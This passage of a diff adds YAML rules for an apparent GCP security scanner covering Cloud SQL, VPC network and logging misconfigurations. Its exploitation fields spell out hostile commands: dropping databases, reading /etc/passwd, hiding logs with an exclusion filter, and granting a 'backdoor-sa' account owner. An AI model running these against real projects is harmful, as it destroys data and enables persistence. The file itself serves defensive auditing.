+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1110"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/authorize-networks"
+
+  - id: CR-GCP-SQL-004
+    title: "Cloud SQL automated backups not enabled"
+    severity: high
+    service: cloudsql
+    resource_type: instance
+    description: "Automated backups are not enabled on a Cloud SQL instance. Without automated backups, data recovery in the event of accidental deletion, corruption, or ransomware is not possible through GCP's built-in backup mechanism."
+    impact: "Data loss from any cause (accidental DROP TABLE, ransomware, attacker destroying data) is permanent without backups. The organization's ability to recover from a database compromise or data destruction event is severely limited."
+    remediation: "Enable automated backups: gcloud sql instances patch INSTANCE --backup-start-time=HH:MM. Configure backup retention: gcloud sql instances patch INSTANCE --retained-backups-count=30 --enable-bin-log. Verify backups are running: gcloud sql backups list --instance=INSTANCE."
+    exploitation: "Without backups, a data destruction attack is devastating. After gaining database access: DROP DATABASE production; or DELETE FROM users;. The organization has no recovery mechanism. Ransomware attacks specifically check for and destroy backups before encrypting data."
+    compliance:
+      - "CIS-GCP-6.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/backup-recovery/backups"
+
+  - id: CR-GCP-SQL-005
+    title: "Insecure database flags set"
+    severity: high
+    service: cloudsql
+    resource_type: instance
+    description: "A Cloud SQL instance has insecure database flags configured, such as local_infile=on (MySQL), log_min_messages=debug (PostgreSQL), or other settings that weaken security. These flags can enable dangerous database functionality or expose sensitive information."
+    impact: "Insecure flags like local_infile allow attackers to read files from the database server. Debug logging may expose sensitive query data. Disabled audit logging eliminates the ability to detect unauthorized access. Permissive authentication settings weaken access controls."
+    remediation: "Review and update database flags: gcloud sql instances describe INSTANCE --format='value(settings.databaseFlags)'. Set secure flags: gcloud sql instances patch INSTANCE --database-flags=local_infile=off,log_connections=on,log_disconnections=on,log_min_messages=warning. For PostgreSQL, enable pgAudit: gcloud sql instances patch INSTANCE --database-flags=cloudsql.enable_pgaudit=on."
+    exploitation: "With local_infile enabled on MySQL: LOAD DATA LOCAL INFILE '/etc/passwd' INTO TABLE exfil; to read server files. With debug logging: sensitive data may appear in logs accessible via Cloud Logging. With audit logging disabled: SQL injection and data exfiltration go undetected. Check flags: gcloud sql instances describe INSTANCE --format=json | jq '.settings.databaseFlags'."
+    compliance:
+      - "CIS-GCP-6.1"
+      - "CIS-GCP-6.2"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5"
+    mitre_attack:
+      - "T1190"
+      - "T1562.001"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/flags"
+      - "https://cloud.google.com/sql/docs/postgres/flags"
+
+  - id: CR-GCP-SQL-006
+    title: "Cloud SQL deletion protection not enabled"
+    severity: medium
+    service: cloudsql
+    resource_type: instance
+    description: "Deletion protection is not enabled on a Cloud SQL instance. Without deletion protection, the instance can be deleted by any principal with the cloudsql.instances.delete permission, either accidentally or maliciously."
+    impact: "An attacker with sufficient permissions can permanently delete the database instance and all associated data. Accidental deletion by administrators is also possible. While backups may survive instance deletion, the disruption and recovery time can be significant."
+    remediation: "Enable deletion protection: gcloud sql instances patch INSTANCE --deletion-protection. Verify: gcloud sql instances describe INSTANCE --format='value(settings.deletionProtectionEnabled)'. Also implement backup retention to survive instance deletion."
+    exploitation: "With cloudsql.instances.delete permission: gcloud sql instances delete INSTANCE --quiet. Without deletion protection, this immediately destroys the instance. An attacker performing a destructive action can eliminate the database and potentially its backups, causing catastrophic data loss."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/deletion-protection"
+
+  - id: CR-GCP-SQL-007
+    title: "Cloud SQL using default database flags"
+    severity: medium
+    service: cloudsql
+    resource_type: instance
+    description: "A Cloud SQL instance is using all default database flags without hardening. Default configurations for MySQL, PostgreSQL, and SQL Server are optimized for compatibility rather than security, and may have insecure defaults for authentication, logging, and network behavior."
+    impact: "Default flags may leave audit logging disabled, allow insecure authentication methods, enable unnecessary features, and not enforce connection encryption. This increases the attack surface and reduces visibility into database operations."
+    remediation: "Apply security-hardened database flags. For PostgreSQL: gcloud sql instances patch INSTANCE --database-flags=log_connections=on,log_disconnections=on,log_checkpoints=on,log_lock_waits=on,log_min_error_statement=error,log_temp_files=0. For MySQL: gcloud sql instances patch INSTANCE --database-flags=local_infile=off,skip_show_database=on."
+    exploitation: "Default PostgreSQL: pg_stat_statements may be disabled, preventing query audit. Default MySQL: local_infile may be on, allowing file reads via SQL injection. Enumerate flags: gcloud sql instances describe INSTANCE --format='value(settings.databaseFlags)'. Empty output indicates all defaults, which is an insecure configuration."
+    compliance:
+      - "CIS-GCP-6.2"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1190"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/flags"
+
+  - id: CR-GCP-SQL-008
+    title: "Cloud SQL point-in-time recovery not enabled"
+    severity: medium
+    service: cloudsql
+    resource_type: instance
+    description: "Point-in-time recovery (PITR) is not enabled on a Cloud SQL instance. PITR uses binary logs (MySQL) or write-ahead logs (PostgreSQL) to allow recovery to any point in time, not just the last backup."
+    impact: "Without PITR, recovery is limited to the last full backup. Data changes between backups are lost. For databases with frequent writes, this can represent hours of lost transactions. PITR is critical for recovering from precise-time incidents like data corruption or malicious modification."
+    remediation: "Enable PITR (requires binary logging for MySQL): gcloud sql instances patch INSTANCE --enable-bin-log --enable-point-in-time-recovery. Configure backup retention for the desired recovery window: gcloud sql instances patch INSTANCE --retained-backups-count=30 --retained-transaction-log-days=7."
+    exploitation: "Without PITR, an attacker who modifies data at a known time (e.g., changing financial records) cannot be precisely recovered from. The organization must accept the full backup state, potentially losing legitimate transactions. This is valuable for sophisticated attacks targeting data integrity rather than availability."
+    compliance:
+      - "CIS-GCP-6.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.1"
+    mitre_attack:
+      - "T1485"
+    references:
+      - "https://cloud.google.com/sql/docs/mysql/backup-recovery/pitr"
+
+  # ============================================================================
+  # Network Rules (CR-GCP-NET-001 through CR-GCP-NET-005)
+  # ============================================================================
+
+  - id: CR-GCP-NET-001
+    title: "Overpermissive VPC firewall rule"
+    severity: high
+    service: network
+    resource_type: firewall_rule
+    description: "A VPC firewall rule allows traffic on all ports (or a wide range of ports) from broad source ranges. Overpermissive firewall rules defeat the purpose of network segmentation and expose services to unnecessary risk."
+    impact: "Broad firewall rules expose all services running on targeted instances to the allowed source ranges. This includes potentially vulnerable services, management interfaces, and debugging ports that should not be accessible. The attack surface of every targeted instance is maximized."
+    remediation: "Review all firewall rules: gcloud compute firewall-rules list --format='table(name,network,direction,sourceRanges,allowed)'. Restrict rules to specific ports and source ranges. Delete overly permissive rules: gcloud compute firewall-rules delete RULE_NAME. Use service accounts or tags to scope rules to specific instances."
+    exploitation: "Enumerate overpermissive rules: gcloud compute firewall-rules list --filter='sourceRanges:0.0.0.0/0' --format='table(name,allowed)'. For rules allowing all ports, scan targeted instances: nmap -p- TARGET_IP. Find unexpected open services like debug ports, admin interfaces, or databases. Use as entry points for further exploitation."
+    compliance:
+      - "CIS-GCP-3.6"
+      - "CIS-GCP-3.7"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1190"
+    references:
+      - "https://cloud.google.com/vpc/docs/firewalls"
+
+  - id: CR-GCP-NET-002
+    title: "VPC flow logs not enabled"
+    severity: medium
+    service: network
+    resource_type: subnet
+    description: "VPC Flow Logs are not enabled on one or more subnets. Flow logs capture metadata about IP traffic flowing through VPC network interfaces, providing visibility for security monitoring, forensics, and troubleshooting."
+    impact: "Without flow logs, there is no network-level audit trail for traffic within the VPC. Lateral movement, data exfiltration, and unauthorized network access cannot be detected through network traffic analysis. Incident response and forensics are severely hampered."
+    remediation: "Enable flow logs on all subnets: gcloud compute networks subnets update SUBNET --region=REGION --enable-flow-logs --logging-aggregation-interval=interval-5-sec --logging-flow-sampling=1.0 --logging-metadata=include-all. For cost optimization, adjust sampling rate and aggregation interval while maintaining security visibility."
+    exploitation: "Without flow logs, an attacker can perform lateral movement and data exfiltration without network-level detection. Port scanning internal networks, connecting to internal services, and transferring data out of the VPC leave no trace. Check for missing flow logs: gcloud compute networks subnets list --format='table(name,region,logConfig.enable)'."
+    compliance:
+      - "CIS-GCP-3.8"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.2"
+    mitre_attack:
+      - "T1562.008"
+      - "T1046"
+    references:
+      - "https://cloud.google.com/vpc/docs/using-flow-logs"
+
+  - id: CR-GCP-NET-003
+    title: "Private Google Access not enabled"
+    severity: medium
+    service: network
+    resource_type: subnet
+    description: "Private Google Access is not enabled on a subnet. Without Private Google Access, instances without external IP addresses cannot reach Google APIs and services, forcing the use of public IPs or NAT for GCP API access."
+    impact: "Without Private Google Access, instances must have public IPs or use Cloud NAT to access Google APIs and services. This increases the attack surface by requiring public IPs or additional network infrastructure. It may also force sensitive API traffic through the public internet."
+    remediation: "Enable Private Google Access on the subnet: gcloud compute networks subnets update SUBNET --region=REGION --enable-private-ip-google-access. This allows instances with only internal IPs to reach Google APIs through internal routing."
+    exploitation: "Without Private Google Access, the need for public IPs or NAT creates additional attack surface. Instances forced to have public IPs are scannable: gcloud compute instances list --filter='networkInterfaces[0].accessConfigs[0].natIP:*'. NAT gateways become chokepoints that can be targeted."
+    compliance:
+      - "CIS-GCP-3.8"
+      - "SOC2-CC6.1"
+    mitre_attack:
+      - "T1046"
+    references:
+      - "https://cloud.google.com/vpc/docs/configure-private-google-access"
+
+  - id: CR-GCP-NET-004
+    title: "Default network exists in project"
+    severity: medium
+    service: network
+    resource_type: network
+    description: "The default VPC network still exists in the project. The default network comes with pre-created firewall rules that allow internal traffic and SSH/RDP/ICMP from the internet, which may not align with the organization's security requirements."
+    impact: "The default network's pre-created firewall rules allow SSH (22), RDP (3389), and ICMP from 0.0.0.0/0, plus all internal traffic between instances. Resources accidentally deployed to the default network are immediately exposed to these permissive rules."
+    remediation: "Delete the default network and its firewall rules: gcloud compute firewall-rules delete default-allow-internal default-allow-ssh default-allow-rdp default-allow-icmp. Then: gcloud compute networks delete default. Create custom VPC networks with explicit firewall rules. Enforce via Organization Policy: constraints/compute.skipDefaultNetworkCreation."
+    exploitation: "Instances in the default network are immediately accessible via SSH and RDP from the internet. Enumerate resources in the default network: gcloud compute instances list --filter='networkInterfaces.network:default'. These instances are likely reachable: nmap -p 22,3389 EXTERNAL_IP. Internal traffic between all instances in the default network is unrestricted."
+    compliance:
+      - "CIS-GCP-3.1"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1046"
+      - "T1021"
+    references:
+      - "https://cloud.google.com/vpc/docs/vpc#default-network"
+
+  - id: CR-GCP-NET-005
+    title: "Firewall rule logging not enabled"
+    severity: low
+    service: network
+    resource_type: firewall_rule
+    description: "Logging is not enabled on VPC firewall rules. Without firewall rule logging, there is no record of which firewall rules are matching traffic, making it impossible to audit network access patterns or detect anomalous connections."
+    impact: "Without firewall rule logging, security teams cannot determine which connections were allowed or denied by specific rules. This eliminates visibility into network access patterns and makes it impossible to detect scanning, lateral movement, or policy violations at the firewall level."
+    remediation: "Enable logging on firewall rules: gcloud compute firewall-rules update RULE_NAME --enable-logging. For all rules: for rule in $(gcloud compute firewall-rules list --format='value(name)'); do gcloud compute firewall-rules update $rule --enable-logging; done. Send logs to Cloud Logging for analysis."
+    exploitation: "Without firewall logging, an attacker's network activities (port scans, lateral movement, data exfiltration) are not logged at the firewall level. Even if flow logs are enabled, firewall rule logs provide additional context about which rules matched. This reduces detection capabilities during active exploitation."
+    compliance:
+      - "CIS-GCP-3.9"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.2"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://cloud.google.com/vpc/docs/firewall-rules-logging"
+
+  # ============================================================================
+  # Logging Rules (CR-GCP-LOG-001 through CR-GCP-LOG-005)
+  # ============================================================================
+
+  - id: CR-GCP-LOG-001
+    title: "Audit logging not enabled for all services"
+    severity: high
+    service: logging
+    resource_type: audit_config
+    description: "Data Access audit logs (DATA_READ and DATA_WRITE) are not enabled for all GCP services. By default, only Admin Activity logs are enabled. Data Access logs capture API calls that read or modify resource data, providing critical visibility for security monitoring."
+    impact: "Without Data Access logs, there is no record of who accessed or modified data in GCP services. Storage object reads, database queries, secrets access, and other sensitive operations go unrecorded. Security incidents involving data access cannot be investigated."
+    remediation: "Enable Data Access audit logs for all services: gcloud projects get-iam-policy PROJECT_ID > policy.yaml. Add auditConfigs for all services with DATA_READ and DATA_WRITE log types. Apply: gcloud projects set-iam-policy PROJECT_ID policy.yaml. At minimum, enable for Cloud Storage, BigQuery, Cloud SQL, Secrets Manager, and IAM."
+    exploitation: "With audit logging disabled, an attacker can access and exfiltrate data without leaving audit trails. Read secrets: gcloud secrets versions access latest --secret=SECRET. Access storage: gsutil cp gs://BUCKET/sensitive.csv . Query BigQuery: bq query 'SELECT * FROM dataset.table'. None of these data access operations generate audit log entries if Data Access logs are disabled."
+    compliance:
+      - "CIS-GCP-2.1"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.2"
+    mitre_attack:
+      - "T1562.008"
+      - "T1530"
+    references:
+      - "https://cloud.google.com/logging/docs/audit/configure-data-access"
+
+  - id: CR-GCP-LOG-002
+    title: "Log sinks not configured"
+    severity: medium
+    service: logging
+    resource_type: sink
+    description: "No log sinks are configured to export audit logs to long-term storage or a SIEM solution. Without log sinks, audit logs are retained only for the Cloud Logging default retention period (30 days for data access logs, 400 days for admin activity logs) and cannot be analyzed externally."
+    impact: "Logs are lost after the retention period, making historical investigation impossible. Without export to a SIEM, automated threat detection and correlation across GCP and other environments is not possible. Compliance requirements for long-term log retention may not be met."
+    remediation: "Create a log sink to export logs: gcloud logging sinks create SINK_NAME storage.googleapis.com/BUCKET_NAME --log-filter='logName:\"cloudaudit.googleapis.com\"'. Or export to BigQuery for analysis: gcloud logging sinks create SINK_NAME bigquery.googleapis.com/projects/PROJECT/datasets/DATASET. Or to Pub/Sub for SIEM integration."
+    exploitation: "Without log sinks, an attacker who maintains access for more than the retention period operates without any historical audit trail. Specifically, data access logs expire in 30 days. If the attacker waits 31 days between actions, there is no log correlation possible. Admin activity logs last 400 days but cannot be modified; without export, they are only in Cloud Logging."
+    compliance:
+      - "CIS-GCP-2.2"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.5"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://cloud.google.com/logging/docs/export"
+
+  - id: CR-GCP-LOG-003
+    title: "Log exclusion filters overly broad"
+    severity: high
+    service: logging
+    resource_type: exclusion
+    description: "Log exclusion filters are configured that exclude a broad range of audit log entries from being stored. Overly broad exclusion filters can hide critical security events by preventing their recording in Cloud Logging."
+    impact: "Excluded logs are permanently discarded and cannot be recovered. If security-relevant events are excluded (IAM changes, authentication failures, data access), security monitoring is blind to those events. An attacker who can modify exclusion filters can hide their own activities."
+    remediation: "Review all exclusion filters: gcloud logging sinks list --filter='isDisabled=false'. Examine exclusion filter patterns: gcloud logging sinks describe SINK_NAME. Remove or narrow overly broad exclusions. Never exclude audit log entries for IAM, authentication, or data access operations. Monitor for changes to exclusion filters."
+    exploitation: "If an attacker has logging.exclusions.create or logging.exclusions.update permissions, they can create exclusion filters to hide their activities: gcloud logging sinks create hide-my-tracks --log-filter='protoPayload.authenticationInfo.principalEmail=\"attacker@domain.com\"' --exclusion. This prevents logs of the attacker's actions from being stored. Check exclusions: gcloud logging sinks list --format=json."
+    compliance:
+      - "CIS-GCP-2.1"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.2"
+    mitre_attack:
+      - "T1562.008"
+      - "T1562.001"
+    references:
+      - "https://cloud.google.com/logging/docs/exclusions"
+
+  - id: CR-GCP-LOG-004
+    title: "Alerting policy not configured"
+    severity: medium
+    service: logging
+    resource_type: alert_policy
+    description: "No Cloud Monitoring alerting policies are configured for critical security events. Without alerts, security-relevant events such as IAM policy changes, firewall rule modifications, or audit log configuration changes go unnoticed until a manual review."
+    impact: "Security incidents are not detected in real-time. IAM privilege escalation, firewall rule modifications, audit log tampering, and other critical events occur without notification. The mean time to detect (MTTD) for security incidents is significantly increased."
+    remediation: "Create alerting policies for critical events: gcloud alpha monitoring policies create --policy-from-file=alert-policy.json. At minimum, alert on: IAM policy changes, firewall rule changes, audit log config changes, Cloud Storage permission changes, service account key creation, and project ownership changes."
+    exploitation: "Without alerting, an attacker can perform privilege escalation and persistence activities without triggering notifications. Create a new admin SA: gcloud iam service-accounts create backdoor-sa. Grant owner: gcloud projects add-iam-policy-binding PROJECT --member='serviceAccount:backdoor-sa@PROJECT.iam.gserviceaccount.com' --role='roles/owner'. Without alerts, this goes unnoticed until the next manual audit."
+    compliance:
+      - "CIS-GCP-2.4"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.6"
+    mitre_attack:
+      - "T1562.008"
+      - "T1098"
+    references:
+      - "https://cloud.google.com/monitoring/alerts"
+      - "https://cloud.google.com/logging/docs/alerting/log-based-alerts"
+
+  - id: CR-GCP-LOG-005
+    title: "VPC flow logs not exported to SIEM"
+    severity: medium
+    service: logging
+    resource_type: sink
+    description: "VPC flow logs are enabled but not exported to a SIEM or centralized security analytics platform. Flow logs stored only in Cloud Logging have limited retention and cannot be correlated with events from other security data sources."
+    impact: "Network traffic metadata is not available for security correlation and advanced threat detection. SIEM-based detection rules that identify lateral movement, data exfiltration, and C2 communication patterns cannot leverage VPC flow log data. Historical network analysis beyond the Cloud Logging retention period is impossible."
+    remediation: "Create a log sink specifically for VPC flow logs: gcloud logging sinks create flow-log-sink pubsub.googleapis.com/projects/PROJECT/topics/TOPIC --log-filter='resource.type=\"gce_subnetwork\" AND logName:\"compute.googleapis.com%2Fvpc_flows\"'. Configure the SIEM to ingest from the Pub/Sub topic. Alternatively, export to BigQuery for long-term analysis."
+    exploitation: "Without SIEM integration for flow logs, network-based indicators of compromise are not correlated with application and authentication events. An attacker performing low-and-slow data exfiltration over allowed ports can evade detection because the flow log data is not analyzed by threat detection rules. SIEM detection rules for C2 beaconing patterns, DNS tunneling, and unusual data transfer volumes cannot operate without flow log data."
+    compliance:
+      - "CIS-GCP-2.9"
+      - "SOC2-CC7.1"
+      - "PCI-DSS-10.5"
+    mitre_attack:
+      - "T1562.008"
+      - "T1537"
+    references:
+      - "https://cloud.google.com/vpc/docs/using-flow-logs"
+      - "https://cloud.google.com/logging/docs/export"
